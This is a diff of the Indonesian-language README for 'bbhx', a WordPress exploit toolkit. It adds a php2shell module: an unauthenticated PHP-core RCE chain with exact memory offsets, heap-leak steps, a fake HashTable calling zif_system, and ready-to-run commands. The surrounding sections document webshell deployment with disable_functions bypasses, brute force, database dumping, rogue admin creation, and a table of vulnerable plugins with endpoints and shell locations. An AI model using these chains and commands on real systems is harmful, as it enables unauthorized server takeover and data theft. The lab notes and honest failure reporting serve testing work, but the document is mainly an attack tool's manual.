@@ -1,8 +1,8 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `3.8.0`
+**Versi:** `3.9.0`
 **Bahasa:** PHP 8.1+ (CLI, multi-file: `bbhx.php` + `lib/*.php`)
-**Dites di:** Windows + PHP 8.2.12, WordPress 7.0.1 (wp2shell, MySQL/MariaDB) & WordPress 7.2 (lab plugin, SQLite); Linux WSL Ubuntu 24.04 + PHP 8.3.6, WordPress 7.2 SQLite (locateandfilter, ics-calendar, tema NasaTheme mock, HFE 2.9.6, stack fingerprint)
+**Dites di:** Windows + PHP 8.2.12, WordPress 7.0.1 (wp2shell, MySQL/MariaDB) & WordPress 7.2 (lab plugin, SQLite); Linux WSL Ubuntu 24.04 + PHP 8.3.6, WordPress 7.2 SQLite (locateandfilter, ics-calendar, tema NasaTheme mock, HFE 2.9.6, stack fingerprint); Docker `php:8.4.26-apache` (chain php2shell A1/B1 + evidence gate/profil/leak parser — RCE penuh belum kebukti, lihat v3.9.0)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command / panel web
 
 `bbhx` itu tool CLI buat ngetes keamanan WordPress: recon → cari vuln → dapetin akses (lewat plugin rentan tanpa kredensial, brute force, atau kredensial valid) → pasang webshell PHP (`?bbhx=<command>`; sejak **v3.1.0** shell-nya = **bbhx shell v4**: exec engine + bypass `disable_functions` (pcntl_exec/FFI/COM/LD_PRELOAD) + file manager + DB/dump + PHP eval + aksi WP lengkap (`wpadmin`/`wpplugins`/`wpplugin`/`wpthemes`/`wpposts`/`wppost`/`wpusers`/`wpuserdel`/`wpconfig`/`wpcli`) + panel web ber-kunci `?bbhx=panel&k=<key>` dengan tab WordPress, plus action `upgrade` buat naikin shell lama ke v4) → eksekusi command di server. Sejak **v2.5.0** kodenya di-split: `bbhx.php` cuma entry point (args + dispatch), logic-nya pecah jadi module-module di folder `lib/` biar gak pusing baca satu file raksasa.
@@ -23,7 +23,22 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v3.8.0 (rilis terakhir) — lane baru: fingerprint + DB CVE WordPress core / PHP / web server (tanpa plugin)
+### v3.9.0 (rilis terakhir) — modul php2shell (CVE-2026-109618 / CVE-2026-109619, unauth RCE PHP core)
+
+- **Modul baru `lib/mod-php2shell.php`** (prefix `p2s_*`, action CLI `php2shell`, `cmd_php2shell()`): implementasi chain **pure 9bie** untuk lane core/PHP/server (tanpa plugin). Gate pakai DB stack (`stack_hits()` / `stack_ver_vuln()`): PHP 8.4.26 / 8.3.35 / ≤ 8.1 (EOL) kena; fixed 8.2.35 / 8.3.36 / 8.4.27 / 8.5.12; 8.6+ aman.
+- **Profil exact-build yang didukung cuma satu**: `php-8.4.26-mod-php-trixie-amd64` (`chain=production_modphp`, image stock `php:8.4.26-apache`, Debian trixie, amd64; sha256 `libphp.so` `51663cf883b1…`; `display_errors=Off`, `memory_limit=128M`, `post_max_size=8M`, `session.upload_progress.enabled=On`, prefork 150 worker). Offset: `zif_system` `0x465370`, `zval_ptr_dtor` `0x65eb60`, `htdata` `0xF8398`; delta libphp-main `0x1A00000..0x1F00000`; bucket main diharap 87 pointer.
+- **Alur chain** (mirror byte-level dari referensi `exploit.py` + `pure/`):
+  1. `p2s_pin_workers()`: tahan `workers-1` koneksi POST parsial (`Content-Length: 1048576` tanpa body) supaya cuma 1 child Apache yang melayani chain; `--workers 1` = tanpa pin.
+  2. `p2s_warm()` → `p2s_send_a1()`: multipart **chunked** (~body raksasa, bypass `post_max_size`) berisi `PHP_SESSION_UPLOAD_PROGRESS` + 860 field file nested depth-64 + filler → OOM di END-cleanup `send_cookie`, session upload progress nyangkut. Target menjawab HTTP 500 (headers-only).
+  3. `p2s_send_b1()`: POST chunked ~33 MB (`LEAK_SPEC` 14×G:511 + G:400 + G:511 + X:900) → OOB read window heap → `Set-Cookie: PHPSESSID=<urlencoded>`; `p2s_parse_leak()` decode cookie, scan qword 8-byte di rentang `0x7f0000000000..0x800000000000`, ambil qword paling umum = `zval_ptr_dtor`, hitung `libphp = zdtor - dtor`, bucket 2 MiB, buang bucket libphp + bucket id dominan, urutkan kandidat berdasarkan `|count - 87|` lalu count, saring delta `libphp - main` ∈ `0x1A00000..0x1F00000` (maks 3 kandidat).
+  4. `p2s_send_a2()` (plain POST, 880 nested + 115 filler) → `p2s_send_b2()` (500 spray `s%09d` + `p2s_build_ht()` 384 B: fake HashTable + fake `execute_data` + fake `zend_string` berisi command, `pDestructor = zif_system`) → `p2s_fetch_proof()` polling `--fetch URL` (baseline sebelum chain, harus code 200, body non-kosong, beda dari baseline).
+- **Opsi**: `--profile NAMA` (default auto dari versi PHP + Apache), `--workers N` (default 150; 1 = tanpa pin), `--retries N` (default 3), `--probe` (berhenti setelah leak, tanpa A2/B2), `--cmd CMD` (default `id`; maks **200 byte**, tanpa NUL), `--fetch URL` (bukti eksekusi; relatif/absolut), `--zif-offset/--dtor-offset/--htdata-offset HEX` (override kalibrasi manual, ditandai di output), `--force` (jalankan walau gate bilang safe). Tanpa `--fetch`: status `ok=false` + warning **blind** (gak pernah klaim sukses tanpa bukti). Command max 200 byte, butuh PHP CLI 64-bit (`PHP_INT_SIZE >= 8`).
+- **Katalog `p2s_catalog()`** (info, belum didukung): 9 build godylockz — `production` cuma 8.4.26 mod_php trixie; `legacy` (8.3.35, 8.4.25, 8.4.26 bookworm, 8.5.11, php-lab) belum di-port; `8.3.33` leak-only; `fpm` (7.4.33, 8.4.26-fpm) butuh `session.upload_progress.cleanup=Off` dan belum didukung. Profil yang gak cocok ditolak dengan daftar katalog (`p2s_catalog_for_version()`).
+- **Batasan**: cuma Apache **mod_php prefork** amd64 + build exact (offset beda = salah alamat → biasanya crash worker, bukan RCE); FPM / threaded MPM / cli-server / aarch64 / legacy belum didukung; langkah leak **probabilistik** — di lab lokal hanya muncul ~2 dari ~40 percobaan container fresh (30/30 percobaan background fresh-container gagal di leak; A1 HTTP 500 + B1 HTTP 200/decode 819208 B selalu muncul).
+- **Selftest** 66 cek hijau (+9: `vuln: php2shell` gate DB versi; `p2s_gate`; `p2s_pick_profile` auto 8.4.26+apache → production, nginx/8.4.27 ditolak; `p2s catalog`; `p2s_target`; `p2s_build_ht` + `p2s_spray` layout offset; `p2s_forge_fill`; `p2s A2/B2 builders` 997/998 part + nest_name cocok; `p2s_parse_leak` sintetis 50×dtor + 100 id + 87 main + decoy → main tunggal, cookie invalid/zero ditolak).
+- **Tes lab Linux** (WSL Docker `php:8.4.26-apache` stock, port 18110, `display_errors=Off`, 128M, prefork 150; container `--single` untuk uji cepat): `php2shell --probe` → gate `PHP 8.4.26` + `apache 2.4.69`, profil auto `php-8.4.26-mod-php-trixie-amd64` (sha256 libphp cocok `51663cf883b1…`), worker pin 149/149, A1 HTTP 500 headers-only 211 B berulang, B1 HTTP 200 dengan `Set-Cookie` ter-decode 819208 B — parse leak gagal (`tidak ada pointer heap di window leak`) di percobaan yang dijalankan; loop 14 container fresh single-worker (`--workers 1 --retries 1`) juga 14/14 gagal di leak; **RCE penuh (A2/B2 + bukti file) belum pernah tercapai di lab lokal** (chain Python referensi `exploit.py` juga gagal 3/3 di lab yang sama). `cmd_php2shell` jujur melaporkan gagal/`ok=false` bila leak gagal.
+
+### v3.8.0 — lane baru: fingerprint + DB CVE WordPress core / PHP / web server (tanpa plugin)
 
 - **Modul baru `lib/mod-stack.php`** (prefix `stack_*`, **read-only / informasional, bukan jalur shell**; action CLI `stack`, juga dipanggil `scan` & `vuln`):
   - `stack_parse_server($server, $headers)`: deteksi produk + versi dari `Server` header — Apache, nginx, OpenResty, LiteSpeed, Microsoft-IIS, Caddy, PHP built-in (`PHP x.y.z Development Server`); versi PHP dari `X-Powered-By` / `Server` (`PHP/x.y.z`), hint LiteSpeed dari header `X-LiteSpeed-*`, CDN dari `cf-ray`/`x-sucuri-id`, proxy dari `Via`.
@@ -38,7 +53,7 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 - **CLI**: action baru `stack` (entry `bbhx.php` + `cmd_stack()`), blok `STACK (WP core / PHP / web server)` ikut muncul di `scan` & `vuln`; JSON `--json` dapat key `stack` + `stack_hits`.
 - **Selftest** 57 cek hijau (+3: `stack parse OK` — parser Apache/nginx/LiteSpeed/PHP built-in/cloudflare + PHP header + WP `?ver=` fallback + phpinfo; `stack core+PHP DB OK` — WP 7.1.1 kena 87902/119977/baseline, 7.1.4 baseline doang, 7.2 aman; PHP 8.3.36 aman php2shell, batch Des kena di 8.3.37/8.6.0, aman di 8.3.38/8.6.1, EOL 8.1 flag; `stack server DB OK` — nginx 1.31.8/1.30.6 vs 1.31.9/1.30.7, Apache 2.4.70 vs 2.4.72, LiteSpeed hidden/6.3.6/6.3.7/6.3.8).
 - **Tes lab Linux** (WSL `/opt/hfe-lab`, WP 7.2 + PHP 8.3.6 built-in server `php -S`): action `stack` → `WordPress core 7.2 (meta generator)`, `PHP 8.3.6 (x-powered-by)`, hit `PHP 8.3.6 [CVE-2026-109618, CVE-2026-109619] php2shell` + `[CVE-2026-151113 ...] batch Des 2026`; web server `[?]` tidak terdeteksi karena `php -S` gak ngirim `Server` header (cuma `X-Powered-By`) — diuji di unit test pakai header Apache/nginx/LiteSpeed.
-- **Belum ada modul exploit** core/PHP/server di luar wp2shell — lane ini murni fingerprint + DB dulu; kandidat exploit berikutnya: php2shell (CVE-2026-109618/109619), nginx HTTP/2 (CVE-2026-123007/123633), Apache mod_http2 (CVE-2026-119618/137827), WP core 87902/119977.
+- **Belum ada modul exploit** core (87902/119977), nginx HTTP/2 (123007/123633) — lane ini awalnya murni fingerprint + DB; modul exploit pertama lane core/PHP = php2shell (v3.9.0).
 
 ### v3.7.0 — advisory 8 plugin (Des 2026) + probe read-only HFE (WPSEC-2026-6703)
 
@@ -463,6 +478,7 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `wpcli` | Jalanin WP-CLI di target lewat shell v4: `--cmd "plugin list"`. |
 | `upgrade` | Upgrade shell lama di target (v1/v2/v3 → v4, atau `--force` tulis ulang v4 + kunci panel baru); fallback file baru kalau in-place gagal. |
 | `stack` | **Lane core/PHP/web server** (read-only, tanpa plugin): fingerprint versi WP core + PHP + web server, lalu cocokkan ke DB stack (`vuln_db()['stack']`) — WP core CVE-2026-87902 / CVE-2026-119977 / baseline 7.1.5, PHP php2shell + batch Des 2026, nginx / Apache / LiteSpeed. Juga ikut jalan di `scan` & `vuln`. |
+| `php2shell` | **Exploit CVE-2026-109618 / CVE-2026-109619** (unauth RCE PHP core, chain pure 9bie): gate versi PHP dari DB stack → pilih profil exact-build (cuma `php-8.4.26-mod-php-trixie-amd64`, Apache mod_php prefork) → pin worker → A1 (OOM chunked) → B1 (OOB leak `libphp`/`main`) → A2 → B2 (fake `zend_reference` + fake HashTable `pDestructor=zif_system`, `--cmd`) → bukti via `--fetch URL`. Opsi `--profile`, `--workers`, `--retries`, `--probe`, `--cmd`, `--fetch`, `--zif-offset/--dtor-offset/--htdata-offset`, `--force`. Leak probabilistik; tanpa `--fetch` gak klaim sukses (blind). |
 | `auto` | **FULL AUTO**: `scan` → `plan` (vektor dari `vuln_db` + plugin + tema) → `inject` (tema NasaTheme + semua modul unauth / admin / reset / login + auto-inject `ics-calendar`) → `info` → `cmd` (`whoami` / `--auto-cmd`) → laporan tahap. Opsi: `--only a,b`, `--skip a,b`, `--dry-run`, `--auto-cmd CMD`. |
 | `exploit` | Alias dari `auto` (scan + inject sekaligus). |
 | `selftest` | Tes internal tool (gak butuh `-u`): version compare, parser multicall, lint shell & snippet, builder shell v4 (kunci + bypass + aksi WP + runtime 403/HTML/wpconfig), generator zip, sinkronisasi DB, plan auto, tema output, lane tema (hit/plan/zip NasaTheme). |
@@ -486,7 +502,7 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `--out FILE` | File lokal hasil `pull` (default: nama file remote) atau `dump` (default: `bbhx_dump_<host>.sql`). |
 | `--tables a,b` | Subset tabel buat action `dump` (default: semua tabel). |
 | `--key KEY` | Kunci panel shell v3/v4 (`k`) kalau gak ada di state (mis. pakai `--shell-url` tanpa state). |
-| `--force` | Action `upgrade`: tulis ulang walau sudah v4 (kunci panel baru). |
+| `--force` | Action `upgrade`: tulis ulang walau sudah v4 (kunci panel baru). Action `php2shell`: jalankan chain walau gate DB bilang versi PHP aman. |
 | `--only a,b` | Action `auto`/`exploit`: cuma coba vektor slug ini (mis. `locateandfilter,ics-calendar`, `wp2shell`/`core`). |
 | `--skip a,b` | Action `auto`/`exploit`: lewati vektor slug ini (mis. `gravityforms,wp-rocket`). |
 | `--dry-run` | Action `auto`/`exploit`: scan + plan doang, gak kirim request inject. |
@@ -517,6 +533,14 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `--pe-alt` | Kalau versi > 4.2.1 (udah ditambal): coba upload biasa pakai ekstensi PHP alternatif (`php8`/`php9`/`php10`) yang mungkin diizinkan `file_types` admin. |
 | `--ap-url URL` | Payload server manual buat modul ActivityPub. Default: bbhx nyalain server sendiri (`php -S`, port 8080/80) — target harus bisa nge-reach mesin bbhx. URL = base; modul nge-append `/p/<n>`. Server user harus serve payload polyglot WebP+PHP + header `Content-Disposition` yg sama. |
 | `--wpr-url URL` | Payload server manual buat modul WP Rocket (default: bbhx nyalain server TLS sendiri di port 443/8080/80). URL = base; server user harus serve `/p.css` (CSS `body{background:url(https://<host>/<shell>)`}) + `/<shell>` (payload PHP) lewat HTTPS. |
+| `--profile NAMA` | `php2shell`: pilih profil exact-build manual (default: auto dari versi PHP + Apache; cuma `php-8.4.26-mod-php-trixie-amd64` yang didukung). |
+| `--workers N` | `php2shell`: MaxRequestWorkers prefork target untuk worker pinning (default `150` → 149 holder; `1` = tanpa pin, buat lab single-worker). |
+| `--retries N` | `php2shell`: jumlah percobaan chain penuh (default `3`). |
+| `--probe` | `php2shell`: berhenti setelah A1 + B1 leak berhasil (tanpa A2/B2, tanpa RCE). |
+| `--fetch URL` | `php2shell`: URL diisi command (`--cmd`) sebagai bukti eksekusi; bbhx ambil baseline sebelum chain lalu verifikasi sesudahnya (code 200, body non-kosong, beda dari baseline). Tanpa `--fetch` hasil selalu `ok=false` (blind). |
+| `--zif-offset HEX` | `php2shell`: override offset `zif_system` (kalibrasi manual; ditandai di output). |
+| `--dtor-offset HEX` | `php2shell`: override offset `zval_ptr_dtor` (kalibrasi manual). |
+| `--htdata-offset HEX` | `php2shell`: override offset fake HashTable di main chunk (default dari profil `0xF8398`). |
 | `--json` | Output JSON murni di stdout (buat dipipe ke `jq` / tool lain). Log debug ke stderr. Gagal total tetap exit code 1. |
 | `--no-color` | Matiin warna ANSI. |
 | `--debug` | Log debug ke stderr (`[dbg] ...`). |
@@ -599,6 +623,12 @@ php bbhx.php -u http://target.local shell
 # atau server HTTPS manual yang serve /p.css + /<shell>
 php bbhx.php -u http://target.local shell --wpr-url https://payload.example.com
 
+# php2shell (CVE-2026-109618/109619, lane core/PHP): cuma build exact php:8.4.26-apache (prefork 150)
+php bbhx.php -u http://target.local php2shell --probe                 # gate + A1 + B1 leak doang
+php bbhx.php -u http://target.local php2shell --retries 5 --cmd "id>/var/www/html/p1" --fetch /p1
+php bbhx.php -u http://target.local php2shell --workers 1             # lab single-worker (tanpa pin)
+php bbhx.php -u http://target.local php2shell --profile php-8.4.26-mod-php-trixie-amd64 --force
+
 # output JSON murni
 php bbhx.php -u http://target.local enum --json > enum.json
 php bbhx.php -u http://target.local cmd --cmd "whoami" --json
@@ -643,6 +673,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 
 | Plugin / target | Rentan | CVE | Endpoint | Shell mendarat di |
 |---|---|---|---|---|
+| **PHP core (`php2shell`)** (lane core/PHP, action `php2shell`) | PHP < 8.2.35 / < 8.3.36 / < 8.4.27 / < 8.5.12 (8.6+ aman); profil cuma `php:8.4.26-apache` amd64 | CVE-2026-109618 + CVE-2026-109619 | `POST /index.php` multipart chunked A1 (OOM) → B1 (OOB leak) → A2/B2 (fake `zend_reference` + HashTable `pDestructor=zif_system`) | **bukan file shell:** `zif_system(<--cmd>)` di worker Apache (bukti via `--fetch URL`); lift ke file shell terserah operator |
 | **WordPress core (`wp2shell`)** | 6.9.0–6.9.4, 7.0.0–7.0.1 (fixed 6.9.5/7.0.2) | CVE-2026-63030 + CVE-2026-60137 | `POST /wp-json/batch/v1` atau `/?rest_route=/batch/v1` — outer/inner batch desync → SQLi `author_exclude` → UNION 23 kolom `wp_posts` → seed 4 `oembed_cache` → forge changeset + parent cycle → `parse_request` re-entry admin → `POST /wp/v2/users` | **bukan shell:** bikin administrator `wp_svc_<8hex>`; login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
 | `wp-file-manager` | ≤ 6.8 | CVE-2020-25213 | `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` (elFinder `cmd=open` → `cmd=upload`) | `wp-content/plugins/wp-file-manager/lib/files/<shell>` |
 | `simple-file-list` | ≤ 4.2.2 | CVE-2020-36847 | `wp-content/plugins/simple-file-list/ee-upload-engine.php` (upload `.png`) → `ee-file-engine.php` (rename ke `.php`) | `wp-content/uploads/simple-file-list/<nama-random>.php` |
@@ -663,6 +694,13 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 | `zella-theme` (tema) | ≤ 2.6.2 (fixed 2.6.3) | CVE-2026-75873 | **tema aktif** — endpoint + field sama (`action=wp_handle_upload`, `zip_packet_font`), font upload action tanpa capability/nonce → unzip ke `uploads/nasa-custom-fonts/<nama arsip>/` | `wp-content/uploads/nasa-custom-fonts/<dir>/<shell>` (shell langsung) |
 
 ### Catatan per modul
+
+#### php2shell (lane core/PHP — bukan plugin)
+
+- **Gate**: `p2s_gate()` fingerprint versi PHP dari header (`X-Powered-By` / `Server` / fallback `stack_fp`) lalu cocokkan ke `vuln_db()['stack']['php']`; versi safe ditolak kecuali `--force`. Profil dipilih `p2s_pick_profile()` dari versi PHP + `Server` (Apache) + versi build; yang didukung cuma **`php-8.4.26-mod-php-trixie-amd64`** (stock `php:8.4.26-apache`, sha256 `libphp.so` `51663cf883b1…`). Build lain (bookworm/legacy/FPM/8.3.33 leak-only/aarch64) cuma muncul di katalog sebagai info dan ditolak.
+- **Prasyarat target**: Apache **mod_php prefork** (`MaxRequestWorkers 150`, `--workers` sesuai), Debian trixie amd64, `display_errors=Off`, `memory_limit=128M`, `post_max_size=8M` (di-bypass pakai chunked), `session.upload_progress.enabled=On` + `cleanup=On`.
+- **Chain**: pin 149 koneksi POST parsial → warm → A1 (multipart chunked ~62 MB: progress `k` + 860 nested file depth-64 + 14 filler + 78 big + 20 burner; OOM di END-cleanup → HTTP 500) → B1 (chunked ~33 MB `LEAK_SPEC` 14×G:511 + G:400 + G:511 + X:900; OOB read → `Set-Cookie PHPSESSID` ~819 KB) → parse leak (`zval_ptr_dtor` paling umum, `libphp = zdtor - 0x65eb60`, bucket 2 MiB, delta `0x1A00000..0x1F00000`, target main count 87) → A2 (plain, 880 nested + 115 filler) → B2 (plain, spray 384 B `zend_reference` tiap 32 B + fake HashTable `pDestructor=zif_system`, `argc=1`, arg string `--cmd`) → bukti `--fetch URL` (polling ±5 s, code 200, non-kosong, beda dari baseline; baseline diambil sebelum chain).
+- **Keterbatasan jujur**: langkah leak **probabilistik** (di lab lokal ~2 dari ~40 percobaan awal; 30/30 percobaan background fresh-container + 14/14 container single-worker loop gagal di leak; `exploit.py` referensi juga gagal 3/3 di lab yang sama) — kalau leak gagal, `cmd_php2shell` lapor gagal (`ok=false`, exit 1) setelah `--retries`. Offset exact-build: build beda = salah alamat → biasanya crash worker, bukan RCE (gate gak bisa verifikasi sha256 libphp dari remote, hanya versi PHP + Server). Tanpa `--fetch` output `ok=false` + warning blind. `--probe` berhenti setelah leak. Override offset (`--zif-offset` dkk) ditandai "offset override" di output.
 
 - **wp-file-manager (CVE-2020-25213)** — root volume elFinder = `lib/files/` (bukan `uploads/`). Versi 8.x udah ditutup: `connector.minimal.php` 404, upload cuma lewat `admin-ajax` + nonce + `manage_options`.
 - **simple-file-list (CVE-2020-36847)** — butuh plugin **aktif** dan folder `wp-content/uploads/simple-file-list/` udah ada (dibuat plugin saat shortcode/list-nya dibuka). Shell diupload sebagai `<name>.png` (lolos whitelist ekstensi) dengan token `md5('unique_salt' . timestamp)`, lalu di-rename lewat `ee-file-engine.php` (`eeFileAction=Rename|<name>.php`) — fungsi rename gak cek ekstensi. Nama file random `bbhx<hex>`. Kalau admin ganti upload dir dari default, modul gagal (path default di-hard-code).
@@ -1119,9 +1157,11 @@ bbhx/
 │  ├─ mod-nasa-fonts.php # modul unauth lane tema: Flozen (CVE-2025-49071) / Zella (CVE-2026-75873) wp_handle_upload + zip_packet_font -> unzip uploads/nasa-custom-fonts
 │  ├─ auto.php         # orkestrasi FULL AUTO: cmd_auto (scan -> plan -> inject -> info -> cmd), auto_plan, filter --only/--skip
 │  ├─ mod-wp2shell.php # modul core unauth: WP2Shell (CVE-2026-63030 + CVE-2026-60137) REST batch desync + SQLi -> admin baru
+│  ├─ mod-stack.php    # lane core/PHP/server: fingerprint + DB CVE stack (read-only)
+│  ├─ mod-php2shell.php # modul core unauth: php2shell (CVE-2026-109618/109619) chain pure 9bie A1/B1/A2/B2 -> zif_system
 │  ├─ login.php        # strategi pasca-login: REST media, plugin zip, theme/plugin editor
 │  ├─ acquire.php      # orchestrator acquire_shell()
-│  └─ commands.php     # action CLI: scan/vuln/enum/brute/shell/cmd/panel/info/ls/pull/push/sql/dump/wpadmin/wpusers/wpuserdel/wpplugins/wpplugin/wpthemes/wpposts/wppost/wpconfig/wpcli/upgrade/ics/auto/exploit/selftest
+│  └─ commands.php     # action CLI: scan/vuln/enum/brute/shell/cmd/panel/info/ls/pull/push/sql/dump/wpadmin/wpusers/wpuserdel/wpplugins/wpplugin/wpthemes/wpposts/wppost/wpconfig/wpcli/upgrade/ics/hfe/stack/php2shell/auto/exploit/selftest
 └─ README.md           # dokumentasi ini
 ```
 
